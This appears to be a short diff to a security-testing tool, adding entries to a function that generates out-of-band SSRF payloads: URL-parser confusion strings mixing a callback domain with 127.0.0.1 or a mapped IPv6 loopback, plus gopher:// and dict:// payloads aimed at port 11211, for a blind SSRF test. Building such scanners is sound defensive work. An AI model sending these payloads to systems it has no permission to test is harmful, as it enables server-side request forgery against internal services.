@@ -303,6 +303,11 @@ def generate_oob_payloads(oob_domain: str) -> List[str]:
         f"https://{oob_domain}/",
         f"http://user:pass@{oob_domain}/",
         f"http://{oob_domain}#@127.0.0.1",
+        f"http://{oob_domain}@127.0.0.1/",
+        f"http://127.0.0.1@{oob_domain}/",
+        f"http://[::ffff:127.0.0.1]@{oob_domain}/",
+        f"gopher://{oob_domain}/_",
+        f"dict://{oob_domain}:11211/",
     ]
 
 def test_blind_ssrf(base_url: str, params: List[str], oob_domain: str,
